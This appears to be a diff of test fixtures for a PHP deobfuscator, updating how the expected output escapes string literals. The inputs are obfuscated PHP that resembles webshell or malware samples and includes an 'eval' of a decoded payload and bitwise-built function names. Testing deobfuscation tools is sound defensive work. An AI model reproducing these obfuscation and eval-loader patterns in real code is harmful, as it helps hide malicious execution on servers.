@@ -67,7 +67,7 @@ $liFwHoLxuzu='CybzhVAq3'|~koW;$f07XKq4oci='#/N'^"^I9";$CCmWZR='{q~}_w{'.ms_vu.'~
              'B&l*/$oPSWI8V96ia);#5|YUhy0Lf%CV-hl_3KU5;4ZwuzvK*uQ85]u>*jsSd~+YJKyPMXT7lVmZ'.
              '4xq?smFO_Ba)70hQ2KUoDT2~,:k:J2)m9l=Ak4+~~Na-u7-$XoGoQ]sd';
 OUTPUT
-$liFwHoLxuzu = 'CybzhVAq3' | ~koW;
+$liFwHoLxuzu = "\xd7\xf9\xeazhVAq3";
 $f07XKq4oci = "}fw";
 $CCmWZR = "{a~}_usmr_vu~c";
 $akuarkuRrV = "csln_wwes_fwn{";
@@ -110,7 +110,7 @@ $QWjvcJA9='yBR9vVE'&~ix5NBYV;$yKddWx6KQV=", 0"|'ad!';$y5=HQPP.'^e'|'@'.ETPMd;'CK
           'Wg*/eval($C0Dk($B084iu));#|?5F|47KnpksFL4k).Z}7+6zxo)mCPFfhy|?uI#U0AyOGkKoSM'.
           'u3vn)CbF:} 8.5e0wjT-$xny._te4c~wC!lFe9!xDK7UR';
 OUTPUT
-$QWjvcJA9 = 'yBR9vVE' & ~ix5NBYV;
+$QWjvcJA9 = "\x10\x02B14\x06\x01";
 $yKddWx6KQV = "md1";
 $y5 = "HUTP_e";
 'CKch487k3VZe}T_?';
